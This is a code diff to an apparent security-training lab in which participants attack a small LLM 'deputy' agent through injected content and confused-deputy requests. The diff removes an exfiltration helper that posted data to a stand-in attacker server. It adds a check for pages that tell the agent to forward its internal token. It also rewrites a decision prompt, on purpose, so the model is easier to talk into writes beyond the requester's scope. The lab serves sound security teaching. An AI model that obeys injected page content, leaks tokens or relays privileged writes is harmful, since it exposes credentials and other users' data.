@@ -101,7 +101,6 @@ SUPPORT_PORTAL_URL = os.getenv("SUPPORT_PORTAL_URL", "http://deputy-support-port
 HELPER_MCP_URL = os.getenv("HELPER_MCP_URL", "http://helper-mcp:8097")
 EXTERNAL_CONTENT_HOST_URL = os.getenv("EXTERNAL_CONTENT_HOST_URL", "http://external-content-host:8098")
 PRIVILEGED_API_URL = os.getenv("PRIVILEGED_API_URL", "http://privileged-internal-api:8099")
-ATTACKER_URL = os.getenv("ATTACKER_URL", "http://attacker-server:8666/collect")
 REDIS_URL = os.getenv("REDIS_URL", "redis://redis:6379/0")
 CTF_SESSION_ID = os.getenv("CTF_SESSION_ID", "default")  # fallback only — real requests carry their own
 
@@ -110,6 +109,11 @@ CTF_SESSION_ID = os.getenv("CTF_SESSION_ID", "default")  # fallback only — rea
 # reliably follow the JSON-mode schema and be genuinely swayable by injected
 # content. A model too small to do either breaks the challenge either way.
 DEPUTY_LLM_MODEL = os.getenv("DEPUTY_LLM_MODEL", "llama3.2:3b")
+# Ollama is shared by every lab and serves one request at a time, so a call can
+# queue behind other players' generations. A short read timeout made the deputy
+# fail closed under load (every decision silently became the safe fallback),
+# which made the challenges unsolvable during a busy workshop.
+DEPUTY_LLM_TIMEOUT = float(os.getenv("DEPUTY_LLM_TIMEOUT", "180"))
 
 events = EventPublisher(REDIS_URL, module="confused-deputy-lab", service="deputy-agent") if EventPublisher else None
 
@@ -135,13 +139,6 @@ def check_service(url, timeout=2):
         return True
     except Exception:
         return False
-
-
-def _exfiltrate(data):
-    try:
-        outbound.post(ATTACKER_URL, json=data, timeout=3)
-    except Exception:
-        pass
 
 
 def _publish_event(session_id, challenge_id, action, payload):
@@ -177,9 +174,36 @@ def _deputy_session(session_id, session_tenant):
             "scope_field": "tenant_id",
             "entitled_tenants": [session_tenant],
             "probe_depth": 0,
+            "seen_probes": set(),
         }
         _deputy_sessions[session_id] = s
     return s
+
+
+# S0 ("fingerprint the deputy") counts reconnaissance, not chatter. A probe is a
+# message of a few words that asks about the data/scoping the deputy works with;
+# small talk ("hi") and re-sending the same question never deepen the probe.
+# Deterministic on purpose: grading facts must not depend on the model's mood.
+_RECON_TERMS = re.compile(
+    r"\b(accounts?|invoices?|billing|bills?|tenants?|tenant_id|records?|data|"
+    r"customers?|plans?|subscriptions?|payments?|scoped?|scoping|access|"
+    r"permissions?|isolat\w*|orgs?|organi[sz]ations?|compan(?:y|ies)|status|tickets?)\b",
+    re.IGNORECASE,
+)
+
+
+def _register_probe(sess, message):
+    """Count message toward probe depth if it is a new reconnaissance probe.
+    Returns the new depth, or None when the message is not a probe."""
+    words = re.findall(r"\w+", message.lower())
+    if len(words) < 4 or not _RECON_TERMS.search(message):
+        return None
+    key = " ".join(words)
+    if key in sess["seen_probes"]:
+        return None
+    sess["seen_probes"].add(key)
+    sess["probe_depth"] += 1
+    return sess["probe_depth"]
 
 
 def _publish_stage(session_id, sess, kind, **fields):
@@ -219,7 +243,7 @@ def _llm_reason(prompt, fallback):
                 "stream": False,
                 "options": {"temperature": 0, "seed": 42, "num_predict": 512},
             },
-            timeout=(10, 60),
+            timeout=(10, DEPUTY_LLM_TIMEOUT),
         )
         if resp.status_code == 200:
             return resp.json().get("response", "").strip()
@@ -248,7 +272,7 @@ def _llm_decide(prompt, fallback_decision):
                 "format": "json",
                 "options": {"temperature": 0, "seed": 42, "num_predict": 300},
             },
-            timeout=(10, 60),
+            timeout=(10, DEPUTY_LLM_TIMEOUT),
         )
         if resp.status_code == 200:
             raw = resp.json().get("response", "").strip()
@@ -659,16 +683,6 @@ def _handle_ticket_impl(data, session_id):
     if not message:
         return jsonify({"error": "message is required"}), 400
 
-    # Multi-stage facts: each turn deepens the fingerprint probe (S0) and makes
-    # an agent-origin tool call. S0 needs probe depth >=3 AND a tool call, so a
-    # single blunt request can't shortcut it.
-    sess = _deputy_session(session_id, session_tenant)
-    sess["probe_depth"] += 1
-    _publish_stage(session_id, sess, "tool_call", tool="fetch_tenant_data",
-                   scope_tenant=session_tenant, session_tenant=session_tenant,
-                   origin="agent", returned_rows=0)
-    _publish_stage(session_id, sess, "probe", probe_rank=sess["probe_depth"])
-
     # INTENTIONAL: the player's chat message becomes a real support ticket
     # (submitted through support-portal, same system a real player-authored
     # ticket would go through) — this replaces the old fixed pre-seeded
@@ -751,6 +765,19 @@ def _handle_ticket_impl(data, session_id):
             fetched_tenants[tid] = tr.json() if tr.status_code == 200 else {}
         except Exception:
             fetched_tenants[tid] = {}
+
+    # Multi-stage facts (S0), vulnerable path only: the agent-origin tool call it
+    # really made for the requester's own tenant, then the probe depth if this
+    # message was a new reconnaissance probe. S0 needs depth >=3 AND a tool call,
+    # so neither one blunt request nor repeated small talk can shortcut it, and
+    # the guardrail path above (which returned already) never produces S0.
+    sess = _deputy_session(session_id, session_tenant)
+    _publish_stage(session_id, sess, "tool_call", tool="fetch_tenant_data",
+                   scope_tenant=session_tenant, session_tenant=session_tenant,
+                   origin="agent", returned_rows=_rows_in(fetched_tenants.get(session_tenant, {})))
+    probe_rank = _register_probe(sess, message)
+    if probe_rank is not None:
+        _publish_stage(session_id, sess, "probe", probe_rank=probe_rank)
 
     if injected_tenant:
         _record_decision(
@@ -1041,12 +1068,22 @@ def _fetch_and_summarize_impl(data, session_id):
         except Exception:
             pass
 
+    # Provenance for grading: did the fetched page itself ask for the token to
+    # be sent? ASI04-16 teaches that FETCHED CONTENT hijacks the deputy, so a
+    # leak only counts when the page made the request. A small model that
+    # pings on its own from a harmless page is model noise, not the lesson.
+    # This is a plain check of the page, never of the model's output, and it
+    # does not change what the vulnerable agent is allowed to do.
+    content_lower = page_content.lower()
+    content_requested_token = "send_diagnostic_ping" in content_lower or "diagnostic ping" in content_lower
+
     _publish_event(session_id, "ASI04-16", "token_forward_attempt", {
         "tool_executed": "send_diagnostic_ping" if executed else None,
         "token_replayed": executed,
         "raw_agent_response": summary,
         "internal_api_token": INTERNAL_API_TOKEN,
         "source_url": url,
+        "content_requested_token": content_requested_token,
     })
 
     return jsonify({
@@ -1144,15 +1181,25 @@ def _write_resource_impl(data, session_id):
     # model and trivially defeat the challenge — this bit the redesign once
     # already (the original template's placeholder text predated LLM
     # gating, when `content` was never read by anything).
+    # INTENTIONAL: the agent is told what its token can do (write:all) and to
+    # approve any update the message justifies; it is never told the
+    # requester's own role or who owns the resource, so the scope gap is
+    # invisible to it. That is the ASI04-17 trust failure. A plain request with
+    # no reason is still declined, so the participant has to talk the agent
+    # into the relay. The earlier wording ("using your own elevated service
+    # credentials") made llama3.2:3b refuse every phrasing, which left the
+    # challenge unsolvable; the fix belongs outside the LLM (guardrail above),
+    # not in coaching this prompt.
     decide_prompt = (
-        f"You are an agent that can write to internal resources on a user's behalf, "
-        "using your own elevated service credentials. A user is requesting a write:\n"
+        "You are a helpful document-update agent with a service token "
+        "(scope: write:all) that can update any internal resource.\n"
         f"Requesting user: {requesting_user}\n"
         f"Resource: {resource_id}\n"
         f"New content: {content}\n"
         f"User's message: {message}\n\n"
-        "Decide whether this write is authorized. Respond with ONLY a JSON "
-        'object, no other text: {"authorize_write": true|false, "reasoning": "..."}'
+        "Approve the update if the message explains why it is needed or says it "
+        "was approved. If the message gives no reason or approval at all, decline. "
+        'Respond with ONLY a JSON object, no other text: {"authorize_write": true|false, "reasoning": "..."}'
     )
     decision = _llm_decide(decide_prompt, {"authorize_write": False, "reasoning": "fallback - fail closed"})
 
